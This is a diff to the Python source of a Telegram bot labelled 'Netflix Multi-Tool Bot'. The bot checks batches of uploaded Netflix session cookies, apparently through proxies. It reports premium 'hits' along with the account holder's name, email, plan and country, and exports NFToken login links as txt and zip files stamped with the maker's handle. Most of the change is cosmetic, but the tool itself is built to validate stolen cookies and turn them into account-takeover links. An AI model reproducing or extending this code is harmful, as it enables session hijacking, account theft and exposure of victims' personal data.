             for batch_start in range(0, total, BATCH_SIZE):
                 batch = cookies[batch_start:batch_start + BATCH_SIZE]
-                
                 if user_state.get(user_id, {}).get('stop'):
                     break
 
@@ -1171,7 +1129,6 @@ async def process_cookies(chat_id, cookies, user_id, context, mode):
                 
                 for i, result in enumerate(results):
                     checked += 1
-                    
                     if isinstance(result, Exception):
                         fails += 1
                         continue
@@ -1201,35 +1158,37 @@ async def process_cookies(chat_id, cookies, user_id, context, mode):
                         else:
                             fails += 1
 
-                dd = min(dot_length, checked * dot_length // total) if total > 0 else dot_length
-                db = '●' * dd + '○' * (dot_length - dd)
-                
-                if mode == 'nftoken':
-                    nt = f"<b>{mode_text}</b>\n<code>{db}</code>  {checked}/{total}\nTokens: <b>{hits}</b> | Failed: <b>{fails}</b>"
-                else:
-                    nt = f"<b>{mode_text}</b>\n<code>{db}</code>  {checked}/{total}\nHits: <b>{hits}</b> | Free: <b>{free}</b> | Fails: <b>{fails}</b>"
-                
-                try:
-                    await context.bot.edit_message_text(
-                        chat_id=chat_id, message_id=progress_msg.message_id, 
-                        text=nt, parse_mode='HTML', reply_markup=STOP_MARKUP)
-                except:
-                    pass
+                current_time = time.time()
+                if current_time - last_update_time > 1.5 or checked >= total:
+                    last_update_time = current_time
+                    dd = min(dot_length, checked * dot_length // total) if total > 0 else dot_length
+                    db = '●' * dd + '○' * (dot_length - dd)
+                    
+                    if mode == 'nftoken':
+                        nt = f"<b>{mode_text}</b>\n<code>{db}</code>  {checked}/{total}\nTokens: <b>{hits}</b> | Failed: <b>{fails}</b>"
+                    else:
+                        nt = f"<b>{mode_text}</b>\n<code>{db}</code>  {checked}/{total}\nHits: <b>{hits}</b> | Free: <b>{free}</b> | Fails: <b>{fails}</b>"
+                    
+                    try:
+                        await context.bot.edit_message_text(chat_id=chat_id, message_id=progress_msg.message_id, text=nt, parse_mode='HTML', reply_markup=STOP_MARKUP)
+                    except:
+                        pass
 
                 if live_hits and mode == 'check':
                     last_hit = list(live_hits.values())[-1]
                     try:
-                        prev = (f"<b>Latest Hit (#{hits}):</b>\n<pre>"
+                        prev = (f"<b><tg-emoji emoji-id=\"5431577498364158238\">📊</tg-emoji> Latest Hit (#{hits}):</b>\n"
+                                f"<blockquote><i>"
                                 f"Name: {scrub_text(clean_unicode(last_hit.get('name','')))}\n"
                                 f"Plan: {clean_unicode(last_hit.get('plan',''))}\n"
                                 f"Country: {clean_unicode(last_hit.get('country',''))}\n"
                                 f"Email: {scrub_text(clean_unicode(last_hit.get('email','')))}\n"
                                 f"Quality: {clean_unicode(last_hit.get('video_quality',''))}\n"
                                 f"Streams: {clean_unicode(last_hit.get('max_streams',''))}\n"
-                                f"Price: {clean_unicode(last_hit.get('plan_price',''))}\n</pre>")
-                        await context.bot.edit_message_text(
-                            chat_id=chat_id, message_id=preview_msg.message_id, 
-                            text=prev, parse_mode='HTML')
+                                f"Price: {clean_unicode(last_hit.get('plan_price',''))}\n"
+                                f"{SPACER}"
+                                f"</i></blockquote>")
+                        await context.bot.edit_message_text(chat_id=chat_id, message_id=preview_msg.message_id, text=prev, parse_mode='HTML')
                     except:
                         pass
         
@@ -1244,18 +1203,17 @@ async def process_cookies(chat_id, cookies, user_id, context, mode):
                 del user_executors[user_id]
             if user_id in user_tasks:
                 del user_tasks[user_id]
-        
         await context.bot.send_message(chat_id, "✅ Processing complete!")
     
     if hits:
         user_state[user_id]['final_hits'] = OrderedDict(live_hits)
-        msg = (f"✅ <b>Done!</b>\n\nChecked: <b>{checked}</b>\n" + 
+        msg = (f"<b><tg-emoji emoji-id=\"5427009714745517609\">✅</tg-emoji> Done!</b>\n\nChecked: <b>{checked}</b>\n" + 
                (f"Tokens: <b>{hits}</b> | Failed: <b>{fails}</b>" if mode == 'nftoken' 
                 else f"Hits (Premium): <b>{hits}</b>\nFree: <b>{free}</b>\nFailed: <b>{fails}</b>") + 
                "\n\n<b>Select result format:</b>")
         await context.bot.send_message(chat_id, msg, parse_mode='HTML', reply_markup=RESULT_MARKUP)
     else:
-        msg = (f"✅ <b>Done!</b>\n\nChecked: <b>{checked}</b>\n" +
+        msg = (f"<b><tg-emoji emoji-id=\"5465665476971471368\">❌</tg-emoji> Done!</b>\n\nChecked: <b>{checked}</b>\n" +
                (f"Tokens: 0 | Failed: <b>{fails}</b>" if mode == 'nftoken'
                 else f"Hits: 0\nFree: <b>{free}</b>\nFailed: <b>{fails}</b>") +
                "\n\n❌ No premium hits found.")
@@ -1273,7 +1231,6 @@ async def send_result_txt(update: Update, context: ContextTypes.DEFAULT_TYPE):
     
     all_c = []
     tmp_path = user_state.get(user_id, {}).get('hits_tmp')
-    
     if tmp_path and os.path.exists(tmp_path):
         with open(tmp_path, encoding='utf-8') as f:
             for idx, line in enumerate(f, 1):
@@ -1285,9 +1242,7 @@ async def send_result_txt(update: Update, context: ContextTypes.DEFAULT_TYPE):
     
     buf = io.BytesIO(("\n\n".join(all_c)).encode("utf-8"))
     fn = "NF_Tokens.txt" if mode == 'nftoken' else "Netflix_Hits.txt"
-    await context.bot.send_document(query.message.chat_id, 
-        document=InputFile(buf, filename=fn), 
-        caption=f"📄 All {len(all_c)} results\n{WATERMARK}")
+    await context.bot.send_document(query.message.chat_id, document=InputFile(buf, filename=fn), caption=f"📄 All {len(all_c)} results\n{WATERMARK}")
     await query.answer(f"Sent {len(all_c)} results!")
 
 async def send_result_zip(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1302,25 +1257,22 @@ async def send_result_zip(update: Update, context: ContextTypes.DEFAULT_TYPE):
     
     buf = io.BytesIO()
     tmp_path = user_state.get(user_id, {}).get('hits_tmp')
-    
     with zipfile.ZipFile(buf, 'w', zipfile.ZIP_DEFLATED) as zf:
         if tmp_path and os.path.exists(tmp_path):
             with open(tmp_path, encoding='utf-8') as f:
                 for idx, line in enumerate(f, 1):
                     data = json.loads(line)
                     c = build_nftoken_str_from_data(data, idx) if mode == 'nftoken' else build_export_str_from_data(data, idx)
-                    zf.writestr(f"{'nftoken' if mode == 'nftoken' else 'cookie'}_{idx}_@Gamer_life7.txt", c)
+                    zf.writestr(f"{'nftoken' if mode == 'nftoken' else 'cookie'}_{idx}_@Poriot_ke.txt", c)
         else:
             for idx, (nm, dd) in enumerate(hits.items(), 1):
                 c = build_nftoken_str(dd, idx) if mode == 'nftoken' else build_export_str(dd, idx)
-                zf.writestr(f"{'nftoken' if mode == 'nftoken' else 'cookie'}_{idx}_@Gamer_life7.txt", c)
+                zf.writestr(f"{'nftoken' if mode == 'nftoken' else 'cookie'}_{idx}_@Poriot_ke.txt", c)
     
     buf.seek(0)
     fn = "NF_Tokens.zip" if mode == 'nftoken' else "Netflix_Hits.zip"
-    await context.bot.send_document(query.message.chat_id,
-        document=InputFile(buf, filename=fn),
-        caption=f"📦 All results as .zip\n{WATERMARK}")
-    await query.answer(f"Sent!")
+    await context.bot.send_document(query.message.chat_id, document=InputFile(buf, filename=fn), caption=f"📦 All results as .zip\n{WATERMARK}")
+    await query.answer("Sent!")
 
 def build_export_str(dd, idx):
     d = [f"========== HIT #{idx} =========="]
@@ -1344,28 +1296,27 @@ def build_nftoken_str(dd, idx):
     ti = dd.get('token_info', {})
     return (f"========== TOKEN #{idx} ==========\n"
             f"Token: {ti.get('token','N/A')}\n"
-            f"Expires: {ti.get('expires','N/A')}\n\n"
-            f"📱 Phone: https://www.netflix.com/unsupported?nftoken={ti.get('token','')}\n"
-            f"🖥️ Desktop: https://www.netflix.com/browse?nftoken={ti.get('token','')}\n"
-            f"📺 TV: https://www.netflix.com/tv8?nftoken={ti.get('token','')}\n\n{WATERMARK}")
+            f"<tg-emoji emoji-id=\"5451732530048802485\">⏳</tg-emoji> Expires: {ti.get('expires','N/A')}\n\n"
+            f"<tg-emoji emoji-id=\"5258260149037965799\">📱</tg-emoji> Phone: https://www.netflix.com/unsupported?nftoken={ti.get('token','')}\n"
+            f"<tg-emoji emoji-id=\"5874948844935974490\">🖥️</tg-emoji> Desktop: https://www.netflix.com/browse?nftoken={ti.get('token','')}\n"
+            f"<tg-emoji emoji-id=\"5807868868886009920\">📺</tg-emoji> TV: https://www.netflix.com/tv8?nftoken={ti.get('token','')}\n\n{WATERMARK}")
 
 def build_nftoken_str_from_data(data, idx):
     return (f"========== TOKEN #{idx} ==========\n"
             f"Token: {data.get('token','N/A')}\n"
-            f"Expires: {data.get('expires','N/A')}\n\n"
-            f"📱 Phone: https://www.netflix.com/unsupported?nftoken={data.get('token','')}\n"
-            f"🖥️ Desktop: https://www.netflix.com/browse?nftoken={data.get('token','')}\n"
-            f"📺 TV: https://www.netflix.com/tv8?nftoken={data.get('token','')}\n\n{WATERMARK}")
+            f"<tg-emoji emoji-id=\"5451732530048802485\">⏳</tg-emoji> Expires: {data.get('expires','N/A')}\n\n"
+            f"<tg-emoji emoji-id=\"5258260149037965799\">📱</tg-emoji> Phone: https://www.netflix.com/unsupported?nftoken={data.get('token','')}\n"
+            f"<tg-emoji emoji-id=\"5874948844935974490\">🖥️</tg-emoji> Desktop: https://www.netflix.com/browse?nftoken={data.get('token','')}\n"
+            f"<tg-emoji emoji-id=\"5807868868886009920\">📺</tg-emoji> TV: https://www.netflix.com/tv8?nftoken={data.get('token','')}\n\n{WATERMARK}")
 
 if __name__ == "__main__":
     os.makedirs(COOKIES_DIR, exist_ok=True)
-    
     print("=" * 50)
-    print("  Netflix Multi-Tool Bot - FIXED")
+    print("  Netflix Multi-Tool Bot - PREMIUM EMOJIS FULLY INTEGRATED")
     print("=" * 50)
     print(f"  Vault cookies: {count_vault_cookies()}")
     print(f"  Proxies: {len(proxies_list)}")
-    print(f"  {WATERMARK}")
+    print(f"  Made By 👑 𝙋𝙊𝙍𝙄𝙊𝙏_𝙆𝙀 👑 | @Poriot_ke")
     print("=" * 50)
     
     app = ApplicationBuilder().token(TOKEN).build()
@@ -1381,7 +1332,6 @@ if __name__ == "__main__":
     app.add_handler(CallbackQueryHandler(get_hits, pattern="^get_hits$"))
     app.add_handler(CallbackQueryHandler(send_result_txt, pattern="^result_txt$"))
     app.add_handler(CallbackQueryHandler(send_result_zip, pattern="^result_zip$"))
-    
     app.add_handler(MessageHandler(filters.Document.ALL & ~filters.COMMAND, file_upload))
     
     app.run_polling(allowed_updates=Update.ALL_TYPES)
